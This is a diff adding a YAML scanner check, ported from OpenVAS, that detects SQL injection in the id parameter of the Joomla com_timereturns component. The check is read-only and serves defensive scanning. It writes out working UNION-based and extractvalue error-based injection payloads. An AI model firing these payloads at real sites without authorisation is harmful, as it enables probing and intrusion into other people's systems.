@@ -1,0 +1,107 @@
+# Joomla! Time Returns component (com_timereturns) 'id' SQL injection (no CVE)
+#
+# The component's view (index.php?option=com_timereturns&view=timereturns&id=<n>) pastes the id request value
+# into a query whose result has six columns, the first of which is printed into the page.
+#
+# Detection (benign, read-only), for the web root and /joomla, QoD 97:
+#   1. id=-7 UNION ALL SELECT concat(0x4e4f43544953,<a>*<b>),2,3,4,5,6-- - : the database computes the product
+#      of two random 6-digit operands and the page must show NOCTIS<a×b>, which is not in the request, so a page
+#      that only echoes the URL cannot produce it. No table is read.
+#   2. id=1 AND extractvalue(1,concat(0x7e,<a>*<b>)): the database raises "XPATH syntax error: '~<a×b>'".
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_joomla_time_returns_id_param_sql_inj_vuln.nasl (GPL-2.0-only).
+# Improvement: computed marker instead of reading the jos_users table, and an error-based second proof.
+uid: 5854dce3-7c55-4788-b880-f5db3d0db97a
+name: "Joomla! com_timereturns component id SQL injection"
+description: |
+  Tests the Time Returns component for Joomla! (com_timereturns) for SQL injection through the id parameter of its
+  view. In the web root and in /joomla, the test requests the view with an id value that appends a UNION query
+  returning a marker with the product of two random numbers computed by the database, and with an id value that
+  makes the database raise an XPath error carrying the same kind of product. The correct product in the page
+  confirms that the database ran the injected expression; the product is not part of the request, so a page that
+  only echoes the URL is not reported. No table is read and nothing is changed.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.25
+tags: [joomla, com_timereturns, php, mysql, sqli, union, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100000, 999999) }'
+    store_as: m
+
+  - id: mint-product
+    action: script
+    code: '"" + (m.a * m.b)'
+    store_as: prod
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  - id: init-union-r
+    action: set_var
+    var_name: union_r
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/joomla"]
+      var: dir
+
+  - id: init-xp-r
+    action: set_var
+    var_name: xp_r
+    var_value: {status: 0, body: ""}
+
+  - id: inject-union
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_timereturns&view=timereturns&id=-7%20UNION%20ALL%20SELECT%20concat(0x4e4f43544953,{{m.a}}*{{m.b}}),2,3,4,5,6--%20-"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: union_r
+
+  - id: verdict-union
+    action: script
+    code: |
+      if proof == "" && type_of(union_r.body) == "string" && egrep("NOCTIS" + prod + "([^0-9]|$)", union_r.body) != "" { "UNION result NOCTIS" + prod } else { proof }
+    store_as: proof
+
+  - id: inject-xpath
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_timereturns&view=timereturns&id=1%20AND%20extractvalue(1,concat(0x7e,{{m.a}}*{{m.b}}))"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: xp_r
+
+  - id: verdict-xpath
+    action: script
+    code: |
+      if proof == "" && type_of(xp_r.body) == "string" && egrep("XPATH syntax error: (?:'|&#0?39;|&#x27;|&apos;)?~" + prod + "(?:[^0-9]|$)", xp_r.body) != "" { "XPATH syntax error: ~" + prod } else { proof }
+    store_as: proof
+
+  - id: report
+    action: match
+    source: proof
+    pattern: 'NOCTIS|XPATH syntax error'
+    on_match:
+      finding:
+        title: "Joomla! com_timereturns component id SQL injection"
+        description: "The id parameter of the Time Returns component made the database evaluate an injected expression and print its computed result in the page. The parameter is injectable."
+        remediation: "Remove or update the Time Returns component (com_timereturns) and turn off database error display."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "{{proof}} ({{dir}}/index.php?option=com_timereturns, id parameter)"
+      stop: true
